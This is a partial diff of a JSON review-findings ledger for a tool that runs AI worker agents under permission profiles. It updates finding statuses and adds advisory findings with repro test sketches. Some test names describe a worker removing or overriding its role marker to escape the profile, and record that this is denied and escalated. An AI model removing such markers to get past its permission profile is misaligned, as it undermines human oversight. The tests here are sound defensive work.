           "detail": "integrations/specsmd/src/hook/worker-profile.test.ts::worker-permission-profile AC-4, AC-5: marker removal of a bound worker > AC-4 f-7b8b525c51f4 a marker removal of an Orca worker is denied with the profile reason and one escalation line, integrations/specsmd/src/hook/worker-profile.test.ts::worker-permission-profile AC-4, AC-5: marker removal of a bound worker > AC-5 f-7b8b525c51f4 a marker override after the prefix of a subagent bolt worker is escalated",
           "event": "linked-test",
           "round": 1
+        },
+        {
+          "at": "2026-10-21T04:12:43Z",
+          "event": "fixed",
+          "round": 2
         }
       ],
       "id": "f-7b8b525c51f4",
       "last_seen_round": 1,
-      "load_bearing": true,
+      "load_bearing": false,
       "needs_decision": false,
       "regression_of": null,
       "report": {
@@ -1048,10 +1567,16 @@
         "integrations/specsmd/src/hook/worker-profile.test.ts::worker-permission-profile AC-4, AC-5: marker removal of a bound worker > AC-4 f-7b8b525c51f4 a marker removal of an Orca worker is denied with the profile reason and one escalation line",
         "integrations/specsmd/src/hook/worker-profile.test.ts::worker-permission-profile AC-4, AC-5: marker removal of a bound worker > AC-5 f-7b8b525c51f4 a marker override after the prefix of a subagent bolt worker is escalated"
       ],
-      "resolution": null,
+      "resolution": {
+        "by": "gate",
+        "follow_up": "",
+        "kind": "fixed",
+        "rationale": "",
+        "round": 2
+      },
       "severity": "low",
       "severity_reported": "low",
-      "status": "OPEN",
+      "status": "FIXED",
       "verification": {
         "status": "confirmed",
         "votes": [
@@ -1065,7 +1590,7 @@
     },
     {
       "advisory": false,
-      "baseline_state": "new",
+      "baseline_state": "absent",
       "confidence": 0.8,
       "fingerprint": "8721246c9b3555c9777a410482a4c9c026a1d69b70f5b91fcee017f91ddbe493",
       "first_round": 1,
@@ -1088,11 +1613,16 @@
           "detail": "integrations/specsmd/src/run/findings-r1.test.ts::text findings of round 1 > f-8721246c9b35 bolt-start leaves the start of a planned bolt to aidlc-run start before any aidlc-git bolt start",
           "event": "linked-test",
           "round": 1
+        },
+        {
+          "at": "2026-10-21T04:12:43Z",
+          "event": "fixed",
+          "round": 2
         }
       ],
       "id": "f-8721246c9b35",
       "last_seen_round": 1,
-      "load_bearing": true,
+      "load_bearing": false,
       "needs_decision": false,
       "regression_of": null,
       "report": {
@@ -1154,10 +1684,16 @@
       "repro_tests": [
         "integrations/specsmd/src/run/findings-r1.test.ts::text findings of round 1 > f-8721246c9b35 bolt-start leaves the start of a planned bolt to aidlc-run start before any aidlc-git bolt start"
       ],
-      "resolution": null,
+      "resolution": {
+        "by": "gate",
+        "follow_up": "",
+        "kind": "fixed",
+        "rationale": "",
+        "round": 2
+      },
       "severity": "medium",
       "severity_reported": "medium",
-      "status": "OPEN",
+      "status": "FIXED",
       "verification": {
         "status": "confirmed",
         "votes": [
@@ -1171,7 +1707,7 @@
     },
     {
       "advisory": false,
-      "baseline_state": "new",
+      "baseline_state": "absent",
       "confidence": 0.7,
       "fingerprint": "8fea661a413df2cd63cce9cebf7a6cd51e5b084915ea36547b6a8e817a2164f5",
       "first_round": 1,
@@ -1194,11 +1730,16 @@
           "detail": "integrations/specsmd/src/run/findings-r1.test.ts::start findings of round 1 > f-8fea661a413d a model id that is not a native alias makes subagent unavailable",
           "event": "linked-test",
           "round": 1
+        },
+        {
+          "at": "2026-10-21T04:12:43Z",
+          "event": "fixed",
+          "round": 2
         }
       ],
       "id": "f-8fea661a413d",
       "last_seen_round": 1,
-      "load_bearing": true,
+      "load_bearing": false,
       "needs_decision": false,
       "regression_of": null,
       "report": {
@@ -1250,10 +1791,16 @@
       "repro_tests": [
         "integrations/specsmd/src/run/findings-r1.test.ts::start findings of round 1 > f-8fea661a413d a model id that is not a native alias makes subagent unavailable"
       ],
-      "resolution": null,
+      "resolution": {
+        "by": "gate",
+        "follow_up": "",
+        "kind": "fixed",
+        "rationale": "",
+        "round": 2
+      },
       "severity": "medium",
       "severity_reported": "medium",
-      "status": "OPEN",
+      "status": "FIXED",
       "verification": {
         "status": "confirmed",
         "votes": [
@@ -1365,6 +1912,82 @@
       }
     },
     {
+      "advisory": true,
+      "baseline_state": "new",
+      "confidence": 0.8,
+      "fingerprint": "9b6fc93ff9fdd26803d3d8e22863624e50f97cb4cbbff797a2957d0c0c3c865b",
+      "first_round": 2,
+      "fix_attempts": 0,
+      "group": "295d62d9ab75",
+      "history": [
+        {
+          "at": "2026-10-21T04:12:43Z",
+          "event": "ingested",
+          "round": 2
+        }
+      ],
+      "id": "f-9b6fc93ff9fd",
+      "last_seen_round": 2,
+      "load_bearing": false,
+      "needs_decision": false,
+      "regression_of": null,
+      "report": {
+        "category": "call-contract-mismatch",
+        "claim": "For a client other than claude-code the result has `launch.argv` only and `permission_profile: null`, but bolt-start step 7 tells the coordinator to run `launch.prepare` and substitute `{terminal}`, and says the start always writes run/permissions.json.",
+        "confidence": 0.8,
+        "evidence": [
+          {
+            "note": "single-step AgentLaunch without prepare",
+            "ref": "integrations/specsmd/src/run/start.ts:269-281",
+            "role": "source"
+          },
+          {
+            "note": "permission_profile null when the profile is not enforced",
+            "ref": "integrations/specsmd/src/run/start.ts:333",
+            "role": "source"
+          },
+          {
+            "note": "guard: add 'When `launch.prepare` is absent (client other than claude-code), run `launch.argv` as given; no permission profile applies (note `profile_enforced: false`).'",
+            "ref": ".specsmd/aidlc/skills/construction/bolt-start.md:198-199",
+            "role": "missing-guard"
+          }
+        ],
+        "impact": "The coordinator session has no instruction for the new launch form and may stop or improvise. Low because the argv itself is complete and runnable as is.",
+        "location": {
+          "file": ".specsmd/aidlc/skills/construction/bolt-start.md",
+          "line_end": 208,
+          "line_start": 206,
+          "snippet": "- `orca`: run `launch.prepare` exactly as given (one shell word per element) to create the worker terminal, put",
+          "symbol": ""
+        },
+        "needs_decision": false,
+        "origin": "introduced",
+        "recommendation": "Describe both result shapes of the orca backend in the skill, including the absent profile.",
+        "repro": {
+          "kind": "test",
+          "language": "ts",
+          "sketch": "it('bolt-start describes the single-step Orca launch', () => {\n  const skill = readFileSync('.specsmd/aidlc/skills/construction/bolt-start.md', 'utf8');\n  expect(skill).toMatch(/launch\\.prepare[^\\n]*absent|without `launch\\.prepare`/);\n});"
+        },
+        "rule": "backend-selection#AC-4",
+        "severity": "low",
+        "spec_ref": "backend-selection#AC-4",
+        "title": "bolt-start skill gives only the two-step Orca launch; single-step result has no prepare",
+        "trigger": "Catalogue client `codex` -> rule non-claude-client -> runStart returns `launch: { argv: [orca, orchestration, worker-start, --agent, codex, ...] }` (start.ts:269-281) with no `prepare`; the coordinator following bolt-start.md:206-208 looks for `launch.prepare` and a `{terminal}` placeholder that do not exist."
+      },
+      "reporters": [
+        "edge-case"
+      ],
+      "repro_tests": [],
+      "resolution": null,
+      "severity": "low",
+      "severity_reported": "low",
+      "status": "OPEN",
+      "verification": {
+        "status": "unverified",
+        "votes": []
+      }
+    },
+    {
       "advisory": false,
       "baseline_state": "new",
       "confidence": 0.7,
@@ -1456,8 +2079,180 @@
       }
     },
     {
+      "advisory": true,
+      "baseline_state": "new",
+      "confidence": 0.75,
+      "fingerprint": "a8792930b644d400721c931aa9f8dd5591cb110dffecc5f0eed1d1445e0db586",
+      "first_round": 2,
+      "fix_attempts": 0,
+      "group": "c77f2de61c16",
+      "history": [
+        {
+          "at": "2026-10-21T04:12:43Z",
+          "event": "ingested",
+          "round": 2
+        }
+      ],
+      "id": "f-a8792930b644",
+      "last_seen_round": 2,
+      "load_bearing": false,
+      "needs_decision": false,
+      "regression_of": null,
+      "report": {
+        "category": "profile-gap",
+        "claim": "Since the fix of f-1ad29eecb509 every subagent acting in a running subagent bolt worktree is held to the worker profile, whose read commands are only `ls pwd cat head tail wc` and whose git commands exclude `grep` and `blame`, so verifier roles of a subagent bolt get `rg`, `grep`, `git grep` and `git blame` denied with one escalation line each.",
+        "confidence": 0.75,
+        "evidence": [
+          {
+            "note": "non-worker subagents bound by cwd / cd target",
+            "ref": "integrations/specsmd/src/hook/worker-profile.ts:470-481",
+            "role": "source"
+          },
+          {
+            "note": "git commands without grep and blame",
+            "ref": "integrations/specsmd/src/run/profile.ts:62-70",
+            "role": "missing-guard"
+          },
+          {
+            "note": "deny plus escalation line",
+            "ref": "integrations/specsmd/src/hook/worker-profile.ts:900-929",
+            "role": "sink"
+          },
+          {
+            "note": "roles spawn as subagents of the bolt subagent",
+            "ref": ".specsmd/aidlc/templates/construction/bolt-types/tdd-verified-construction-bolt.md:182",
+            "role": "spec"
+          },
+          {
+            "note": "AC-7: every command of the stage is allowed",
+            "ref": "memory-bank/bolts/bolt-execution-runner-44ef99e2/vc-01-plan.md:84",
+            "role": "spec"
+          }
+        ],
+        "impact": "Verification of subagent bolts degrades (roles must fall back to the Grep/Read tools) and the coordinator inbox gets an escalation per search call; nothing is permitted that should be denied. Medium if verifier roles are restricted to Bash for searches.",
+        "location": {
+          "file": "integrations/specsmd/src/run/profile.ts",
+          "line_end": 74,
+          "line_start": 74,
+          "snippet": "const READ_COMMANDS = [\"ls\", \"pwd\", \"cat\", \"head\", \"tail\", \"wc\"] as const;",
+          "symbol": ""
+        },
+        "needs_decision": false,
+        "origin": "introduced",
+        "recommendation": "Add the read-only commands of the role allowlists (rg, grep, git grep, git blame) to the profile, or keep read-only roles under their role rules without the profile.",
+        "repro": {
+          "kind": "test",
+          "language": "ts",
+          "sketch": "it('a verifier role in a running subagent bolt may search the worktree', async () => {\n  const fx = await makeWorkerFixture({ backend: 'subagent' });\n  const role = { agentId: 'a-verifier-1', agentType: 'aidlc-functional-verifier' };\n  const decision = await decide(bashTool(fx.root, `cd ${fx.worktree} && rg -n foo src`, role), {});\n  expect(decision.kind).not.toBe('deny');\n  expect(escalations(fx)).toHaveLength(0);\n});"
+        },
+        "rule": "worker-permission-profile#AC-7",
+        "severity": "low",
+        "spec_ref": "worker-permission-profile#AC-7",
+        "title": "Role subagents now bound to the bolt profile lose their read-only search commands",
+        "trigger": "A subagent bolt worker spawns `aidlc-functional-verifier`, which runs `cd <bolt worktree> && rg -n nativeModel integrations/specsmd/src`: worker-profile.ts:470-481 binds the call (cd target in the run worktree), bashProblem finds no allow rule for `rg`, checkWorkerProfile denies and appends an escalation line (906-929)."
+      },
+      "reporters": [
+        "functional"
+      ],
+      "repro_tests": [],
+      "resolution": null,
+      "severity": "low",
+      "severity_reported": "low",
+      "status": "OPEN",
+      "verification": {
+        "status": "unverified",
+        "votes": []
+      }
+    },
+    {
       "advisory": false,
       "baseline_state": "new",
+      "confidence": 0.7,
+      "fingerprint": "ac492dda34b8963821080f9f31d42713b3409f9a086623cd99986b059dfd9666",
+      "first_round": 2,
+      "fix_attempts": 0,
+      "group": "d552bb5ccadd",
+      "history": [
+        {
+          "at": "2026-10-21T04:12:43Z",
+          "event": "ingested",
+          "round": 2
+        }
+      ],
+      "id": "f-ac492dda34b8",
+      "last_seen_round": 2,
+      "load_bearing": false,
+      "needs_decision": false,
+      "regression_of": null,
+      "report": {
+        "category": "unhandled-branch",
+        "claim": "When neither a trusted topic worktree nor the main work tree holds the intent, decisionLogRoot refuses every decision (also a human checkpoint) and tells the human to run the command in the coordinator work tree, where the gate cannot load the bolt's loop state, so the decision cannot be recorded anywhere.",
+        "confidence": 0.7,
+        "evidence": [
+          {
+            "note": "only the trusted topic worktree and the main work tree are candidates; otherwise ConditionError",
+            "ref": "integrations/specsmd/src/gate/loop/context.ts:440-451",
+            "role": "sink"
+          },
+          {
+            "note": "topicWorktree is null when the named directory does not exist",
+            "ref": "integrations/specsmd/src/autonomy/trusted-root.ts:338-342",
+            "role": "source"
+          },
+          {
+            "note": "trusted level from the topic branch with coordinatorRoot null",
+            "ref": "integrations/specsmd/src/autonomy/trusted-root.ts:384-389",
+            "role": "source"
+          },
+          {
+            "note": "loadState(ctx) runs in ctx.root before authorizeGateDecision, so the suggested coordinator work tree has no state to load",
+            "ref": "integrations/specsmd/src/gate/loop/commands-gates.ts:405-409",
+            "role": "source"
+          },
+          {
+            "note": "guard: before throwing, fall back to a log root that is reachable for the bolt, e.g. `return await topicLogFallback(ctx, intent)` writing the event line under the bolt directory of the worktree marked `untrusted_log: true`, or resolve the topic worktree from `git worktree list` by branch (`entry.branch === refs/heads/<topic_branch>`) instead of only the recorded path",
+            "ref": "integrations/specsmd/src/gate/loop/context.ts:448",
+            "role": "missing-guard"
+          }
+        ],
+        "impact": "A human checkpoint or approval of a bolt can no longer be recorded, so the bolt loop stalls until someone recreates the topic worktree by hand. Before the fix the decision was recorded without an event line; now it is blocked. Higher if the coordinator removes topic worktrees as part of cleanup; lower if topic_worktree is always present for a running bolt.",
+        "location": {
+          "file": "integrations/specsmd/src/gate/loop/context.ts",
+          "line_end": 451,
+          "line_start": 440,
+          "snippet": "`the decision cannot be logged: no topic worktree or main work tree outside the bolt worktree ${ctx.root} holds memory-bank/intents/${intent}; run the command in the coordinator work tree`,",
+          "symbol": "decisionLogRoot"
+        },
+        "needs_decision": false,
+        "origin": "introduced",
+        "recommendation": "Give a human decision in a bolt worktree a log destination that exists whenever the bolt state exists (topic worktree found by branch in git worktree list, or an explicit fallback location), or make the refusal name a remedy that works from the bolt worktree.",
+        "repro": {
+          "kind": "test",
+          "language": "ts",
+          "sketch": "it('PC-5 a human checkpoint in a bolt worktree is recorded when the recorded topic worktree is gone and main lacks the intent', async () => {\n  const repo = await makeTopicRepo({ intent: INTENT, topicWorktree: '/nonexistent/topic' }); // requirements.md at base names a missing topic_worktree\n  await checkoutMainWithoutIntent(repo.main); // main work tree on a branch without memory-bank/intents/<intent>\n  const wt = await addBoltWorktree(repo, BOLT); // bolt/<id> with verification/state.json awaiting-human\n  const run = await gate(wt, ['checkpoint', '--name', 'plan', '--bolt', BOLT, '--approved-by', 'human']);\n  expect(run.code, run.stderr).toBe(0);\n  expect(readState(wt).checkpoints.plan.approved_by).toBe('human');\n  expect(decisionLines(repo)).toHaveLength(1); // one event line in a trusted or explicitly recorded place\n});"
+        },
+        "rule": "runner-plan#PC-5",
+        "severity": "medium",
+        "spec_ref": "runner-plan#PC-5",
+        "title": "Human decision in a bolt worktree is refused with a remedy that cannot work",
+        "trigger": "requirements.md at base_commit names a git.topic_worktree that was removed or moved (worktrees of merged work are deleted routinely), so topicLevel returns trusted with coordinatorRoot null (trusted-root.ts:339-342, 388); the main work tree is on `main` without memory-bank/intents/<intent> (true for this repository: /home/morozfir/orca/Clodus has HEAD refs/heads/main and no parallelisation-44ef99e2 directory). The human runs `aidlc-gate checkpoint --name plan --bolt <id> --approved-by <name>` in the bolt worktree: exit 3 'the decision cannot be logged ... run the command in the coordinator work tree'. Run there, the gate's loadState reads <coordinator>/memory-bank/bolts/<id>/verification/state.json, which exists only in the bolt worktree, and fails."
+      },
+      "reporters": [
+        "edge-case"
+      ],
+      "repro_tests": [],
+      "resolution": null,
+      "severity": "medium",
+      "severity_reported": "medium",
+      "status": "OPEN",
+      "verification": {
+        "status": "unverified",
+        "votes": []
+      }
+    },
+    {
+      "advisory": false,
+      "baseline_state": "absent",
       "confidence": 0.85,
       "fingerprint": "b1ed4a05d4bece6def4ed53f5671ac5aff8667de1df839a56eb52f2ee4520558",
       "first_round": 1,
@@ -1528,7 +2323,7 @@
     },
     {
       "advisory": false,
-      "baseline_state": "new",
+      "baseline_state": "absent",
       "confidence": 0.9,
       "fingerprint": "b87c3019fe8267b611e52994616270976fee9e200c3be1e4d03aa184c90407ec",
       "first_round": 1,
@@ -1551,11 +2346,16 @@
           "detail": "integrations/specsmd/src/run/findings-r1.test.ts::text findings of round 1 > f-b87c3019fe82 the bolt worker definition and the briefs give the D2 prefix and protect AIDLC_BACKEND",
           "event": "linked-test",
           "round": 1
+        },
+        {
+          "at": "2026-10-21T04:12:43Z",
+          "event": "fixed",
+          "round": 2
         }
       ],
       "id": "f-b87c3019fe82",
       "last_seen_round": 1,
-      "load_bearing": true,
+      "load_bearing": false,
       "needs_decision": false,
       "regression_of": null,
       "report": {
@@ -1607,10 +2407,16 @@
       "repro_tests": [
         "integrations/specsmd/src/run/findings-r1.test.ts::text findings of round 1 > f-b87c3019fe82 the bolt worker definition and the briefs give the D2 prefix and protect AIDLC_BACKEND"
       ],
-      "resolution": null,
+      "resolution": {
+        "by": "gate",
+        "follow_up": "",
+        "kind": "fixed",
+        "rationale": "",
+        "round": 2
+      },
       "severity": "low",
       "severity_reported": "low",
-      "status": "OPEN",
+      "status": "FIXED",
       "verification": {
         "status": "confirmed",
         "votes": [
@@ -1624,7 +2430,7 @@
     },
     {
       "advisory": false,
-      "baseline_state": "new",
+      "baseline_state": "unchanged",
       "confidence": 0.8,
       "fingerprint": "c7caf78bc189efc26698eb213513b08b0fa320d98106feccabd83b3e51a13290",
       "first_round": 1,
@@ -1635,10 +2441,16 @@
           "at": "2026-10-20T23:15:55Z",
           "event": "ingested",
           "round": 1
+        },
+        {
+          "at": "2026-10-21T04:12:43Z",
+          "detail": "still-present",
+          "event": "ingested",
+          "round": 2
         }
       ],
       "id": "f-c7caf78bc189",
-      "last_seen_round": 1,
+      "last_seen_round": 2,
       "load_bearing": false,
       "needs_decision": false,
       "regression_of": null,
@@ -1793,7 +2605,7 @@
     },
     {
       "advisory": false,
-      "baseline_state": "new",
+      "baseline_state": "absent",
       "confidence": 0.8,
       "fingerprint": "dad656d4052701dc1ba58ff7931f6923321a3952922a673966d52f8adcd822dc",
       "first_round": 1,
@@ -1816,11 +2628,16 @@
           "detail": "integrations/specsmd/src/run/findings-r1.test.ts::worker profile findings of round 1 > f-dad656d40527 git diff, log and show with --output are denied to a worker like a redirect, integrations/specsmd/src/run/findings-r1.test.ts::worker profile findings of round 1 > f-dd984416c562 verification allow rules stop at the first option, so ordinary test and build forms are allowed",
           "event": "linked-test",
           "round": 1
+        },
+        {
+          "at": "2026-10-21T04:12:43Z",
+          "event": "fixed",
+          "round": 2
         }
       ],
       "id": "f-dad656d40527",
       "last_seen_round": 1,
-      "load_bearing": true,
+      "load_bearing": false,
       "needs_decision": false,
       "regression_of": null,
       "report": {
@@ -1892,10 +2709,16 @@
         "integrations/specsmd/src/run/findings-r1.test.ts::worker profile findings of round 1 > f-dad656d40527 git diff, log and show with --output are denied to a worker like a redirect",
         "integrations/specsmd/src/run/findings-r1.test.ts::worker profile findings of round 1 > f-dd984416c562 verification allow rules stop at the first option, so ordinary test and build forms are allowed"
       ],
-      "resolution": null,
+      "resolution": {
+        "by": "gate",
+        "follow_up": "",
+        "kind": "fixed",
+        "rationale": "",
+        "round": 2
+      },
       "severity": "high",
       "severity_reported": "high",
-      "status": "OPEN",
+      "status": "FIXED",
       "verification": {
         "status": "confirmed",
         "votes": [
@@ -1915,6 +2738,87 @@
             "verdict": "confirm"
           }
         ]
+      }
+    },
+    {
+      "advisory": true,
+      "baseline_state": "new",
+      "confidence": 0.75,
+      "fingerprint": "dc0c768f980c7b2e61b04a1b720bc3bb644208559cd28038e6a034c94a44c1a8",
+      "first_round": 2,
+      "fix_attempts": 0,
+      "group": "c239ffeecfe4",
+      "history": [
+        {
+          "at": "2026-10-21T04:12:43Z",
+          "event": "ingested",
+          "round": 2
+        }
+      ],
+      "id": "f-dc0c768f980c",
+      "last_seen_round": 2,
+      "load_bearing": false,
+      "needs_decision": false,
+      "regression_of": null,
+      "report": {
+        "category": "partial-failure",
+        "claim": "created is set only after gitStart returns, so a timeout of the git step or an exit-0 result without a parsable JSON line rethrows the raw error without naming the branch and worktree that aidlc-git may already have created, and the git-step message even says 'the run was rolled back'.",
+        "confidence": 0.75,
+        "evidence": [
+          {
+            "note": "exec with timeoutMs; a timeout throws",
+            "ref": "integrations/specsmd/src/run/start.ts:474-478",
+            "role": "source"
+          },
+          {
+            "note": "parse failures after a successful exit throw RunConfigError",
+            "ref": "integrations/specsmd/src/run/start.ts:492-513",
+            "role": "source"
+          },
+          {
+            "note": "created set only on success",
+            "ref": "integrations/specsmd/src/run/start.ts:600-601",
+            "role": "sink"
+          },
+          {
+            "note": "guard: when gitStart threw after the process started, look up the planned place (`planned.branch` / `planned.worktree` from start.ts:598) and report it if `existsSync(planned.worktree)` or the branch exists, instead of rethrowing the bare error",
+            "ref": "integrations/specsmd/src/run/start.ts:641",
+            "role": "missing-guard"
+          }
+        ],
+        "impact": "The coordinator sees a timeout or 'printed no JSON result' without the leftover branch and worktree, the case the round-1 fix reports for every later step. Low because both triggers are rare.",
+        "location": {
+          "file": "integrations/specsmd/src/run/start.ts",
+          "line_end": 643,
+          "line_start": 641,
+          "snippet": "if (created === null) {",
+          "symbol": "runStart"
+        },
+        "needs_decision": false,
+        "origin": "introduced",
+        "recommendation": "Treat every failure after the git process was started as a possible leftover and report the planned branch and worktree when they exist.",
+        "repro": {
+          "kind": "test",
+          "language": "ts",
+          "sketch": "it('a git step that exits 0 without JSON reports the planned branch and worktree', async () => {\n  const fixture = makeRunFixture();\n  const fake = fakeExec({ gitStart: () => { createWorktree(fixture, B.short); return { status: 0, stdout: 'done\\n', stderr: '' }; } });\n  const out = await start(fixture, B.short, ['--backend', 'orca'], fake);\n  expect(out.code).not.toBe(0);\n  expect(out.stderr).toMatch(/bolt\\/.*worktree/);\n});"
+        },
+        "rule": "bolt-runner-contract#EC-4",
+        "severity": "low",
+        "spec_ref": "bolt-runner-contract#EC-4",
+        "title": "Failure inside gitStart after aidlc-git created the worktree is not reported",
+        "trigger": "aidlc-git bolt start runs longer than GIT_STEP_TIMEOUT_MS (600 s) after `git worktree add` finished (exec throws ExecTimeoutError), or exits 0 with a stdout whose last `{` line is not the result (start.ts:492-513 throw RunConfigError); created is still null at start.ts:641, the original error is rethrown, and the next `aidlc-run start` is refused by aidlc-git because branch bolt/<id> exists."
+      },
+      "reporters": [
+        "edge-case"
+      ],
+      "repro_tests": [],
+      "resolution": null,
+      "severity": "low",
+      "severity_reported": "low",
+      "status": "OPEN",
+      "verification": {
+        "status": "unverified",
+        "votes": []
       }
     },
     {
@@ -2005,7 +2909,7 @@
     },
     {
       "advisory": false,
-      "baseline_state": "new",
+      "baseline_state": "absent",
       "confidence": 0.75,
       "fingerprint": "e2083d25ff8271d04c57ec30709469f802af4eac3056935eee9632155681ddc9",
       "first_round": 1,
@@ -2028,11 +2932,16 @@
           "detail": "integrations/specsmd/src/run/findings-r1.test.ts::text findings of round 1 > f-e2083d25ff82 the decision record records the residual risk of the worker marker",
           "event": "linked-test",
           "round": 1
+        },
+        {
+          "at": "2026-10-21T04:12:43Z",
+          "event": "fixed",
+          "round": 2
         }
       ],
       "id": "f-e2083d25ff82",
       "last_seen_round": 1,
-      "load_bearing": true,
+      "load_bearing": false,
       "needs_decision": false,
       "regression_of": null,
       "report": {
@@ -2079,10 +2988,16 @@
       "repro_tests": [
         "integrations/specsmd/src/run/findings-r1.test.ts::text findings of round 1 > f-e2083d25ff82 the decision record records the residual risk of the worker marker"
       ],
-      "resolution": null,
+      "resolution": {
+        "by": "gate",
+        "follow_up": "",
+        "kind": "fixed",
+        "rationale": "",
+        "round": 2
+      },
       "severity": "low",
       "severity_reported": "low",
-      "status": "OPEN",
+      "status": "FIXED",
       "verification": {
         "status": "confirmed",
         "votes": [
@@ -2095,8 +3010,84 @@
       }
     },
     {
-      "advisory": false,
+      "advisory": true,
       "baseline_state": "new",
+      "confidence": 0.9,
+      "fingerprint": "e7b546d9ac1e389d4124cf084e2e83cf29dde7b029f1825575f47ffc6ab7559b",
+      "first_round": 2,
+      "fix_attempts": 0,
+      "group": "551861f0c9fe",
+      "history": [
+        {
+          "at": "2026-10-21T04:12:43Z",
+          "event": "ingested",
+          "round": 2
+        }
+      ],
+      "id": "f-e7b546d9ac1e",
+      "last_seen_round": 2,
+      "load_bearing": false,
+      "needs_decision": false,
+      "regression_of": null,
+      "report": {
+        "category": "criterion-wording",
+        "claim": "The accepted decision of f-ff182667d8a1 gives other clients a launch without profile and marker (`permission_profile: null`, no `prepare`), while bolt-runner-contract#AC-2, #AC-4, worker-permission-profile#AC-1, #AC-3 and runner-plan#PC-10 still state a profile path, `AIDLC_ROLE=worker` and `prepare` for every orca start.",
+        "confidence": 0.9,
+        "evidence": [
+          {
+            "note": "permission_profile (path)",
+            "ref": "memory-bank/bolts/bolt-execution-runner-44ef99e2/vc-01-plan.md:33",
+            "role": "spec"
+          },
+          {
+            "note": "profile written for every start",
+            "ref": "memory-bank/bolts/bolt-execution-runner-44ef99e2/vc-01-plan.md:78",
+            "role": "spec"
+          },
+          {
+            "note": "brief without marker for the single-step launch",
+            "ref": "integrations/specsmd/src/run/brief.ts:61-66",
+            "role": "source"
+          }
+        ],
+        "impact": "No behaviour defect; the criteria and the decision disagree and the next inception should name the exemption.",
+        "location": {
+          "file": "integrations/specsmd/src/run/start.ts",
+          "line_end": 333,
+          "line_start": 333,
+          "snippet": "permission_profile: profileEnforced(plan) ? files.profile : null,",
+          "symbol": "resultOf"
+        },
+        "needs_decision": false,
+        "origin": "introduced",
+        "recommendation": "Tighten the wording of these criteria to exempt clients other than claude-code, as decided.",
+        "repro": {
+          "kind": "none",
+          "language": "",
+          "sketch": ""
+        },
+        "rule": "bolt-runner-contract#AC-2",
+        "severity": "info",
+        "spec_ref": "bolt-runner-contract#AC-2",
+        "title": "Criteria still require a profile path and marker that the non-Claude launch omits",
+        "trigger": "codex assignment, `aidlc-run start <bolt> --json`: result has `permission_profile: null`, `launch.prepare` absent, note `profile_enforced: false` (start.ts:258, 333)."
+      },
+      "reporters": [
+        "functional"
+      ],
+      "repro_tests": [],
+      "resolution": null,
+      "severity": "info",
+      "severity_reported": "info",
+      "status": "OPEN",
+      "verification": {
+        "status": "unverified",
+        "votes": []
+      }
+    },
+    {
+      "advisory": false,
+      "baseline_state": "absent",
       "confidence": 0.85,
       "fingerprint": "ed8fdc8a210082977162b86920b86622b9cca9752471109eb6f59a3927ccad66",
       "first_round": 1,
@@ -2119,11 +3110,16 @@
           "detail": "integrations/specsmd/src/run/findings-r1.test.ts::start findings of round 1 > f-ed8fdc8a2100 a non-Claude client gets the single-step worker-start with its orca agent and no claude command",
           "event": "linked-test",
           "round": 1
+        },
+        {
+          "at": "2026-10-21T04:12:43Z",
+          "event": "fixed",
+          "round": 2
         }
       ],
       "id": "f-ed8fdc8a2100",
       "last_seen_round": 1,
-      "load_bearing": true,
+      "load_bearing": false,
       "needs_decision": false,
       "regression_of": null,
       "report": {
@@ -2180,10 +3176,16 @@
       "repro_tests": [
         "integrations/specsmd/src/run/findings-r1.test.ts::start findings of round 1 > f-ed8fdc8a2100 a non-Claude client gets the single-step worker-start with its orca agent and no claude command"
       ],
-      "resolution": null,
+      "resolution": {
+        "by": "gate",
+        "follow_up": "",
+        "kind": "fixed",
+        "rationale": "",
+        "round": 2
+      },
       "severity": "medium",
       "severity_reported": "medium",
-      "status": "OPEN",
+      "status": "FIXED",
       "verification": {
         "status": "confirmed",
         "votes": [
@@ -2193,6 +3195,187 @@
             "verdict": "confirm"
           }
         ]
+      }
+    },
+    {
+      "advisory": true,
+      "baseline_state": "new",
+      "confidence": 0.85,
+      "fingerprint": "f2f5b5b7d8439e6b40fdf87d32a06aad8bad7fdebdde52fdf3b8a6e9912cb6fc",
+      "first_round": 2,
+      "fix_attempts": 0,
+      "group": "49c42776be0a",
+      "history": [
+        {
+          "at": "2026-10-21T04:12:43Z",
+          "event": "ingested",
+          "round": 2
+        }
+      ],
+      "id": "f-f2f5b5b7d843",
+      "last_seen_round": 2,
+      "load_bearing": false,
+      "needs_decision": false,
+      "regression_of": null,
+      "report": {
+        "category": "inconsistent-behavior",
+        "claim": "The new worker check of `aidlc-run finish` compares `AIDLC_BOLT` with the bolt id, but a subagent worker gets only `AIDLC_ROLE=worker AIDLC_BACKEND=subagent` from its prefix and no `AIDLC_BOLT`, so `aidlc-run finish <own bolt>` passes the hook (profile rule `finish <bolt>`) and is then refused with exit 3 by the CLI; the notes claim only that finish refuses a worker naming another bolt.",
+        "confidence": 0.85,
+        "evidence": [
+          {
+            "note": "subagent prefix sets AIDLC_ROLE and AIDLC_BACKEND, not AIDLC_BOLT",
+            "ref": "integrations/specsmd/src/hook/worker-profile.ts:88",
+            "role": "source"
+          },
+          {
+            "note": "profile allows aidlc-run finish <bolt> for every worker backend",
+            "ref": "integrations/specsmd/src/run/profile.ts:206",
+            "role": "spec"
+          },
+          {
+            "note": "refusal keyed on AIDLC_BOLT",
+            "ref": "integrations/specsmd/src/run/cli.ts:251-256",
+            "role": "sink"
+          },
+          {
+            "note": "claim: profile allows finish <own bolt>; finish refuses a worker naming another bolt",
+            "ref": "memory-bank/bolts/bolt-execution-runner-44ef99e2/vc-03-implementation-notes.md:95",
+            "role": "source"
+          },
+          {
+            "note": "only the other-bolt case is tested, with an Orca worker",
+            "ref": "integrations/specsmd/src/run/findings-r1.test.ts:132-143",
+            "role": "test"
+          }
+        ],
+        "impact": "Small: the brief (brief.ts:156) and the skill (bolt-start.md:226-235) have the coordinator end the run, so no documented flow breaks; the profile and the CLI disagree for subagent workers and the profile rule for them is dead. Would rise if the scheduler bolt lets workers end their own runs.",
+        "location": {
+          "file": "integrations/specsmd/src/run/cli.ts",
+          "line_end": 256,
+          "line_start": 251,
+          "snippet": "if (isWorkerRole(context.env) && own !== bolt) {",
+          "symbol": "finishSpec"
+        },
+        "needs_decision": false,
+        "origin": "introduced",
+        "recommendation": "Make the profile and the CLI agree for subagent workers: either bind finish of a subagent worker to its run by the worktree/prefix, or drop the finish allow rule for subagent profiles and state that the coordinator ends every run.",
+        "repro": {
+          "kind": "test",
+          "language": "ts",
